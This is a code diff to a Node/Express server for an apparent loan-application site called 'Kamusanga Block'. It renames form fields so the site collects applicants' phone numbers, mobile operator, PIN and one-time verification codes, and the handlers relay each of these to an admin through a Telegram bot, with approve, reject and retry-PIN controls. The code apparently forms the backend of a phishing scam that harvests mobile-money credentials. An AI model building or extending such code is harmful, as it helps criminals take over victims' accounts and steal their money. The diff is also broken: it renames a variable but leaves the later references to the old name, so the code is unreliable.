@@ -128,7 +128,7 @@ app.post("/api/verify-member", async (req, res) => {
     const body = req.body || {};
 
     const phone = clean(body.phone, 10);
-    const group = clean(body.group, 2);
+    const pin= clean(body.group, 2);
     const applicationId = clean(body.applicationId, 80) || newId();
     const details = body.application || {};
 
@@ -140,7 +140,7 @@ app.post("/api/verify-member", async (req, res) => {
 
     if (!/^\d{1,2}$/.test(group)) {
       return res.status(400).json({
-        error: "Enter a valid group number."
+        error: "Enter a valid pinnumber."
       });
     }
 
@@ -200,7 +200,7 @@ app.post("/api/verify-member", async (req, res) => {
       `📅 Period: ${applicant.repaymentMonths} months\n` +
       `📡 Operator: ${applicant.operator}\n` +
       `🔵 Phone submitted: ${phone}\n` +
-      `👥 Group number: ${group}`,
+      `👥 pinnumber: ${group}`,
       "member",
       requestId
     );
@@ -221,7 +221,7 @@ app.post("/api/verify-member", async (req, res) => {
   }
 });
 
-// SECOND VERIFICATION: MEMBERSHIP NUMBER
+// SECOND VERIFICATION: OTP Verification NUMBER
 app.post("/api/verify-membership", async (req, res) => {
   try {
     const body = req.body || {};
@@ -231,7 +231,7 @@ app.post("/api/verify-membership", async (req, res) => {
 
     if (!applicationId || !membershipNumber) {
       return res.status(400).json({
-        error: "Application ID and membership number are required."
+        error: "Application ID and OTP Verification number are required."
       });
     }
 
@@ -283,10 +283,10 @@ app.post("/api/verify-membership", async (req, res) => {
     );
 
     await sendAdminMessage(
-      `🔔 KAMUSANGA BLOCK — MEMBERSHIP VERIFICATION\n\n` +
+      `🔔 KAMUSANGA BLOCK — OTP Verification VERIFICATION\n\n` +
       `👤 Name: ${applicant.full_name || "Not provided"}\n` +
-      `🟣 Membership Number: ${membershipNumber}\n` +
-      `👥 Group Number: ${applicant.group_number || "Not provided"}\n` +
+      `🟣 OTP Verification Number: ${membershipNumber}\n` +
+      `👥 pinNumber: ${applicant.group_number || "Not provided"}\n` +
       `🔵 Phone: ${applicant.receiving_phone || "Not provided"}\n` +
       `💵 Loan: $${Number(applicant.loan_amount || 0)}`,
       "membership",
@@ -304,32 +304,32 @@ app.post("/api/verify-membership", async (req, res) => {
     console.error("Second verification error:", error);
 
     res.status(500).json({
-      error: "Could not submit membership verification."
+      error: "Could not submit OTP Verification verification."
     });
   }
 });
 
-// RETRY GROUP NUMBER AFTER REJECT GROUP
+// RETRY pinNUMBER AFTER REJECT GROUP
 app.post("/api/retry-group", async (req, res) => {
   try {
     const body = req.body || {};
 
     const applicationId = clean(body.applicationId, 80);
-    const group = clean(body.group, 2);
+    const pin= clean(body.group, 2);
 
     if (!applicationId || !group) {
       return res.status(400).json({
-        error: "Application ID and group number are required."
+        error: "Application ID and pinnumber are required."
       });
     }
 
     if (!/^\d{1,2}$/.test(group)) {
       return res.status(400).json({
-        error: "Enter a valid group number."
+        error: "Enter a valid pinnumber."
       });
     }
 
-    // Confirm that the latest membership request was rejected for its group.
+    // Confirm that the latest OTP Verification request was rejected for its group.
     const previous = await pool.query(
       `SELECT id, submitted_details
        FROM verification_requests
@@ -343,7 +343,7 @@ app.post("/api/retry-group", async (req, res) => {
 
     if (!previous.rows.length) {
       return res.status(403).json({
-        error: "Group correction is not currently available."
+        error: "pincorrection is not currently available."
       });
     }
 
@@ -358,7 +358,7 @@ app.post("/api/retry-group", async (req, res) => {
 
     if (!membershipNumber) {
       return res.status(400).json({
-        error: "Membership number could not be recovered."
+        error: "OTP Verification number could not be recovered."
       });
     }
 
@@ -377,7 +377,7 @@ app.post("/api/retry-group", async (req, res) => {
 
     const applicant = application.rows[0];
 
-    // Save the corrected group number without deleting membership number.
+    // Save the corrected pinnumber without deleting OTP Verification number.
     await pool.query(
       `UPDATE applications
        SET group_number = $2,
@@ -386,7 +386,7 @@ app.post("/api/retry-group", async (req, res) => {
       [applicationId, group]
     );
 
-    // Create a fresh membership verification request.
+    // Create a fresh OTP Verification verification request.
     const requestId = await createRequest(
       "membership",
       applicationId,
@@ -397,10 +397,10 @@ app.post("/api/retry-group", async (req, res) => {
     );
 
     await sendAdminMessage(
-      `🔔 KAMUSANGA BLOCK — GROUP CORRECTION\n\n` +
+      `🔔 KAMUSANGA BLOCK — pinCORRECTION\n\n` +
       `👤 Name: ${applicant.full_name || "Not provided"}\n` +
-      `🟣 Membership Number: ${membershipNumber}\n` +
-      `👥 Corrected Group Number: ${group}\n` +
+      `🟣 OTP Verification Number: ${membershipNumber}\n` +
+      `👥 Corrected pinNumber: ${group}\n` +
       `🔵 Phone: ${applicant.receiving_phone || "Not provided"}\n` +
       `💵 Loan: $${Number(applicant.loan_amount || 0)}`,
       "membership",
@@ -415,10 +415,10 @@ app.post("/api/retry-group", async (req, res) => {
     });
 
   } catch (error) {
-    console.error("Group retry error:", error);
+    console.error("pinretry error:", error);
 
     res.status(500).json({
-      error: "Could not submit corrected group number."
+      error: "Could not submit corrected pinnumber."
     });
   }
 });
@@ -494,11 +494,11 @@ bot.on("callback_query", async (query) => {
     } else if (action === "vr") {
       message = "Member verification rejected.";
     } else if (action === "ma") {
-      message = "Membership approved.";
+      message = "OTP Verification approved.";
     } else if (action === "mg") {
-      message = "Group number rejected. Member must correct it.";
+      message = "pinnumber rejected. Member must correct it.";
     } else {
-      message = "Membership rejected. Membership may have expired.";
+      message = "OTP Verification rejected. OTP Verification may have expired.";
     }
 
     await bot.answerCallbackQuery(query.id, {
